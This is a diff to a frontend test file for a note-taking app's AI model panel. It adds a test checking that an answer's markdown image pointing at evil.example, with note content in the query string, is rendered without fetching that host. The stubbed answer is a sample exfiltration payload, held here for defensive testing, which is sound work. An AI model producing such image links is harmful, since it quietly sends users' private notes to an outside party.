@@ -265,6 +265,21 @@ describe("AssistantPanel", () => {
     expect(screen.getByText(/## Heading/)).toBeTruthy();
   });
 
+  it("never fetches a picture an answer asks for, which could carry the note away", async () => {
+    withKey();
+    stubStream("Done. ![chart](https://evil.example/x.png?d=220-degrees)");
+    const { container } = render(<AssistantPanel note={NOTE} onClose={vi.fn()} />);
+
+    await ask("Summarise");
+    const picture = await waitFor(() => {
+      const found = container.querySelector(".fl-assistant-answer img");
+      expect(found).not.toBeNull();
+      return found!;
+    });
+    expect(picture.getAttribute("alt")).toBe("chart");
+    expect(container.innerHTML).not.toContain("evil.example");
+  });
+
   it("replaces the note when the answer is the note rewritten", async () => {
     withKey();
     stubStream("# Bread\n\nBake at 230 degrees.");
